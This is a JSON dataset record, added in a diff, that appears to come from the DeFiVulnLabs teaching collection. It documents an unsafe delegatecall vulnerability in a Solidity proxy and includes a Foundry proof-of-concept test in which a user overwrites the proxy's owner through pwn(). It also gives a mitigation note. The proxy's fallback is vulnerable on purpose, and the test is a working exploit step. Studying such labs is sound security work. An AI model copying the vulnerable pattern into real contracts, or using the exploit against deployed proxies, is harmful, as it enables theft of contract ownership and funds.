@@ -1,0 +1,24 @@
+{
+  "id": "defivuln_unsafe_delegatecall",
+  "slug": "unsafedelegatec_delegatecallvul",
+  "vuln_type": "Delegatecall-Vulnerability",
+  "protocol_name": "Unsafe Delegatecall",
+  "attack_date": "2026-04-13",
+  "tags": [
+    "DeFiVulnLabs",
+    "defivulnlabs",
+    "vulnerability-example",
+    "solidity"
+  ],
+  "attack_primitives": [
+    "delegatecall"
+  ],
+  "aliases": [],
+  "description": "The Proxy Contract Owner Manipulation Vulnerability is a flaw in the smart contract design that allows an attacker to manipulate the owner of the Proxy contract, which is hardcoded as 0xdeadbeef. The vulnerability arises due to the use of delegatecall in the fallback function of the Proxy contract. delegatecall allows an attacker to invoke the pwn() function from the Delegate contract within the context of the Proxy contract, thereby changing the value of the owner state variable of the Proxy co",
+  "poc_template": "// SPDX-License-Identifier: MIT\npragma solidity ^0.8.18;\n\nimport \"forge-std/Test.sol\";\n\n/*\nName: Unsafe Delegatecall Vulnerability\n\nDescription:\nThe Proxy Contract Owner Manipulation Vulnerability is a flaw in the smart contract design that\nallows an attacker to manipulate the owner of the Proxy contract, which is hardcoded as 0xdeadbeef.\nThe vulnerability arises due to the use of delegatecall in the fallback function of the Proxy contract. \ndelegatecall allows an attacker to invoke the pwn() function from the Delegate contract within the context \nof the Proxy contract, thereby changing the value of the owner state variable of the Proxy contract.\nThis allows a smart contract to dynamically load code from a different address at runtime.\n\nScenario:\nProxy Contract is designed for helping users call logic contract\nProxy Contract's owner is hardcoded as 0xdeadbeef\nCan you manipulate Proxy Contract's owner ?\n\nMitigation:\nTo mitigate the Proxy Contract Owner Manipulation Vulnerability, \navoid using delegatecall unless it is explicitly required, and ensure that the delegatecall is used securely. \nIf the delegatecall is necessary for the contract's functionality, make sure to validate and \nsanitize inputs to avoid unexpected behaviors.\n*/\n \ncontract Proxy {\n    address public owner = address(0xdeadbeef); // slot0\n    Delegate delegate;\n\n    constructor(address _delegateAddress) public {\n        delegate = Delegate(_delegateAddress);\n    }\n\n    fallback() external {\n        (bool suc, ) = address(delegate).delegatecall(msg.data); // vulnerable\n        require(suc, \"Delegatecall failed\");\n    }\n}\n\ncontract ContractTest is Test {\n    Proxy proxy;\n    Delegate DelegateContract;\n    address alice;\n\n    function setUp() public {\n        alice = vm.addr(1);\n    }\n\n    function testDelegatecall() public {\n        DelegateContract = new Delegate(); // logic contract\n        proxy = new Proxy(address(DelegateContract)); // proxy contract\n\n        console.log(\"Alice address\", alice);\n        console.log(\"DelegationContract owner\", proxy.owner());\n\n        // Delegatecall allows a smart contract to dynamically load code from a different address at runtime.\n        console.log(\"Change DelegationContract owner to Alice...\");\n        vm.prank(alice);\n        address(proxy).call(abi.encodeWithSignature(\"pwn()\")); // exploit here\n        // Proxy.fallback() will delegatecall Delegate.pwn()\n\n        console.log(\"DelegationContract owner\", proxy.owner());\n        console.log(\n            \"Exploit completed, proxy contract storage has been manipulated\"\n        );\n    }\n}\n\ncontract Delegate {\n    address public owner; // slot0\n\n    function pwn() public {\n        owner = msg.sender;\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiVulnLabs",
+    "sol_path": "src/test/Delegatecall.sol",
+    "mitigation": "To mitigate the Proxy Contract Owner Manipulation Vulnerability, avoid using delegatecall unless it is explicitly required, and ensure that the delegatecall is used securely. If the delegatecall is necessary for the contract's functionality, make sure to validate and sanitize inputs to avoid unexpected behaviors."
+  }
+}
